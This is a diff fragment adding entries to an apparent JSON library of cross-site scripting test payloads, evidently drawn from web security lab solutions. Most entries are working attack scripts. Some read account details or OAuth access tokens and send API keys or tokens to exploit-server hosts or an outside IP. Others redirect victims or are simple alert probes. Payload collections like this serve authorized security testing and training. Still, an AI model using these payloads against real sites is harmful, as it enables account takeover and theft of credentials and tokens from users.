+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<iframe src=”https://oauth-0ace00b903459d15c097e8df02c000ab.web-security-academy.net/auth?client_id=y7wlhfhlcxdrmwehtm2d8&redirect_uri=https://0a69004f030e9d9cc082e851005100e5.web-security-academy.net/oauth-callback/../post/comment/comment-form&response_type=token&nonce=-621271860&scope=openid%20profile%20email\"></iframe>\n<script>\nwindow.addEventListener('message',function(e){\nfetch(\"/\" + encodeURIComponent(e.data.data))})\n</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>document.location=\"https://YOUR-LAB-ID.web-security-academy.net/my-account;hanzala.js\"</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>window.location = 'https://ac031fee1e9ea877801e43f100040097.web-security-academy.net/oauth-linking?code=...'</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>\nconst urlSearchParams = new URLSearchParams(window.location.hash.substr(1));\nconst token = urlSearchParams.get('access_token');\nfetch('https://oauth-<REDACTED>.oauth-server.net/me', {\n    method: 'GET',\n    headers: {\n        'Authorization': 'Bearer ' + token,\n        'Content-Type': 'application/json'\n    }\n})\n.then(r => r.json())\n.then(j =>\n    fetch('/authenticate', {\n        method: 'POST',\n        headers: {\n            'Accept': 'application/json',\n            'Content-Type': 'application/json'\n        },\n        body: JSON.stringify({\n            email: j.email,\n            username: j.sub,\n            token: token\n        })\n    }).then(r => document.location = '/'))\n</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>\n    fetch('https://<lab-id>.web-security-academy.net/accountDetails', {\n        credentials: 'include'\n    })\n    .then(response => response.json())\n    .then(data => {\n        fetch('https://<exploit-server-id>.exploit-server.net/log?key=' + data.apikey);\n    });\n</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<Script> alert(\"Hello World\"); </Script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<img src=x onerror=\"fetch('http://10.21.31.235:1339')\"/>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>\n\tdocument.location=\"https://stock.ac411fa31f815f5cc0894656004f00b2.web-security-academy.net/?productId=1<script>var r = new XMLHttpRequest(); r.open('get','https://ac411fa31f815f5cc0894656004f00b2.web-security-academy.net/accountDetails',false); r.withCredentials = true; r.send(); const obj=JSON.parse(r.responseText);r.open('get','https://exploit-ac921f151fca5facc0394693015700d9.web-security-academy.net/?user='%2bobj.username%2b'%26apikey='%2bobj.apikey, false); r.send();%3c/script>&storeId=1\"\n</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
+  },
+  {
+    "bug_class": "xss",
+    "context": "HTML/script reflection",
+    "tech": "generic",
+    "waf": "none",
+    "payload": "<script>alert(document.location)</script>",
+    "encoding": "none",
+    "expected_signal": "injected markup reflected or executes in browser",
+    "verify": "check raw reflection and browser DOM/console for execution; include non-executing control"
   }
 ]
